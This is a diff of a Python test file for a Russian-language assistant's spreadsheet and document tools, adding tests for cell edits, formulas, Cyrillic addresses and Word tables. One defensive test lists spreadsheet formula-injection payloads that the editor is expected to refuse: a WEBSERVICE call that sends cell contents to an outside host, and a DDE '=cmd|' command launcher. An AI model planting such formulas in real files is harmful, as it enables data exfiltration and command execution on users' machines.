@@ -1,4 +1,4 @@
-"""Чат и документы: перевод DOCX движком LOVI Word, правка словами, пароль на PDF, быстрые слова."""
+"""Чат и документы: перевод DOCX, правка словами, пароль на PDF, быстрые слова."""
 import os
 import tempfile
 import threading
@@ -97,9 +97,119 @@ class OfficeChat(unittest.TestCase):
 
     def test_memos_cover_new_tools(self):
         from lovi.llm import memos
-        self.assertTrue(any("LOVI Word" in t for t in memos.pick("исправь ошибки в этом договоре")))
+        self.assertTrue(any("edit_document" in t for t in memos.pick("исправь ошибки в этом договоре")))
         self.assertTrue(any("pdf_password" in t for t in memos.pick("поставь пароль на pdf")))
         self.assertTrue(any("TouchPad" in t for t in memos.pick("включи тачпад")))
+
+
+
+class Tables(unittest.TestCase):
+    """Excel из чата: прочитать с адресами, поправить копию, создать с формулами."""
+
+    def setUp(self):
+        import datetime
+        from openpyxl import Workbook
+        from openpyxl.styles import Font
+        self.tmp = tempfile.mkdtemp()
+        self.path = os.path.join(self.tmp, "Смета.xlsx")
+        book = Workbook()
+        ws = book.active
+        ws.title = "Смета"
+        for row in (["Товар", "Кол-во", "Цена", "Дата"], ["Лак красный", 3, 1500, datetime.date(2026, 12, 1)],
+                    ["Пилка", 10, 200, datetime.date(2026, 12, 2)]):
+            ws.append(row)
+        ws["A1"].font = Font(bold=True)
+        ws.column_dimensions["A"].width = 30
+        book.create_sheet("Склад")["A1"] = "Остаток"
+        book.save(self.path)
+
+    def edit(self, changes):
+        from openpyxl import load_workbook
+        from lovi.llm import officeskills
+        state = ctx(self.tmp)
+        made = officeskills.edit_document([self.path], {"changes": changes}, say, lambda: False, state)
+        return load_workbook(made[0]), " ".join(state["notes"]), made[0]
+
+    def test_cells_column_row_and_words(self):
+        book, notes, path = self.edit("E1 => Сумма\nE2:E3 => =B2*C2\n+ Итого | | | | =СУММ(E2:E3)\n"
+                                      "красный => алый\nСклад!B1 => 0,5\nB3 => 12\nнет такого => x")
+        ws = book["Смета"]
+        self.assertEqual([ws["E2"].value, ws["E3"].value, ws["E4"].value], ["=B2*C2", "=B3*C3", "=SUM(E2:E3)"])
+        self.assertEqual([ws["A2"].value, ws["A4"].value, ws["B3"].value, book["Склад"]["B1"].value],
+                         ["Лак алый", "Итого", 12, .5])
+        self.assertFalse(ws["E2"].is_date)                      # слева дата, а сумма датой не стала
+        self.assertTrue(ws["A1"].font.b)
+        self.assertEqual(ws.column_dimensions["A"].width, 30)
+        self.assertIn("E4 = 6900", notes)
+        self.assertIn("«нет такого»", notes)
+        from lovi.llm import page
+        text = page.read_document(path)                         # значений в файле ещё нет: считаем сами
+        self.assertIn("№\tA\tB\tC\tD\tE", text)
+        self.assertIn("6900 [=SUM(E2:E3)]", text)
+
+    def test_cyrillic_address_and_formula_letters(self):
+        book, notes, _ = self.edit("С2 => 1600\nE2 => =В2*С2")   # В и С — русские буквы
+        self.assertEqual((book["Смета"]["C2"].value, book["Смета"]["E2"].value), (1600, "=B2*C2"))
+        self.assertIn("E2 = 4800", notes)
+
+    def test_dangerous_or_empty_is_refused(self):
+        from lovi import toolwork
+        for changes in ('E2 => =WEBSERVICE("http://x.kz/"&A2)', 'E2 => =HYPERLINK("http://x.kz")', "E2 => =cmd|'/c calc'!A1",
+                        "просто текст", "нет такого => x", "Нет!A1 => 5", "A1:ZZ99999 => 1"):
+            with self.assertRaises(toolwork.Failed, msg=changes):
+                self.edit(changes)
+        self.assertEqual(os.listdir(self.tmp), ["Смета.xlsx"])   # обрывков не осталось
+
+    def test_merged_cells_and_codes(self):
+        from openpyxl import load_workbook
+        book = load_workbook(self.path)
+        book.active.merge_cells("A5:C5")
+        book.save(self.path)
+        ws = self.edit("B5 => Итог\nA3 => 007")[0]["Смета"]
+        self.assertEqual((ws["A5"].value, ws["A3"].value), ("Итог", "007"))
+
+    def test_new_table_has_live_formulas(self):
+        from openpyxl import load_workbook
+        from lovi.llm import docs
+        text = ("# Смета\n\n| Товар | Кол-во | Цена | Сумма |\n|---|---|---|---|\n| Лак | 3 | 1500 | =B2*C2 |\n"
+                "| Пилка | 10 | 200 | =(B3)*C3 |\n| Итого | | | =СУММ(D2:D3) |\n| x | | | =WEBSERVICE(\"http://x\") |")
+        path = docs.write(text, "xlsx", self.tmp)
+        live, values = load_workbook(path).active, load_workbook(path, data_only=True).active
+        self.assertEqual([live[f"D{n}"].value for n in (2, 3, 4)], ["=B2*C2", "=(B3)*C3", "=SUM(D2:D3)"])
+        self.assertEqual([values[f"D{n}"].value for n in (2, 3, 4)], [4500, 2000, 6500])
+        self.assertEqual(live["D5"].data_type, "s")             # чужая функция осталась текстом
+
+    def test_word_table_reads_by_rows(self):
+        from docx import Document
+        from lovi.llm import page
+        path = os.path.join(self.tmp, "a.docx")
+        doc = Document()
+        table = doc.add_table(rows=2, cols=2)
+        for i, text in enumerate(("Товар", "Цена", "Лак", "1500")):
+            table.cell(i // 2, i % 2).text = text
+        doc.save(path)
+        self.assertEqual([line.split("\t")[:2] for line in page.read_document(path).splitlines()],
+                         [["Товар", "Цена"], ["Лак", "1500"]])
+
+    def test_model_gets_the_tool(self):
+        from types import SimpleNamespace
+        from lovi.llm.page import LlmPage
+        chat = SimpleNamespace(paths=[self.path], earlier_files=lambda: [])
+        for question in ("исправь ошибки", "добавь столбец НДС", "посчитай итог по столбцу"):
+            self.assertTrue(LlmPage.wants_edit(chat, question), question)
+        self.assertFalse(LlmPage.wants_edit(chat, "о чём эта таблица?"))
+        chat.paths = ["a.mp3"]
+        self.assertFalse(LlmPage.wants_edit(chat, "исправь ошибки"))
+
+    def test_editors_are_gone(self):
+        from lovi import home, island, pinsheet, toolbox
+        from lovi.llm import skills
+        gone = {"wordcraft", "gridcraft"}
+        shelves = [key for row in toolbox.CATEGORIES for key in row[4]] + [k for _, keys in pinsheet.GROUPS for k in keys]
+        for keys in (shelves, toolbox.FULL, toolbox.WORDS, island.SHORT, skills.PLACES):
+            self.assertFalse(gone & set(keys))
+        self.assertNotIn("LOVI Word", skills.ABOUT)
+        self.assertNotIn("LOVI Grid", skills.ABOUT)
 
 
 if __name__ == "__main__":
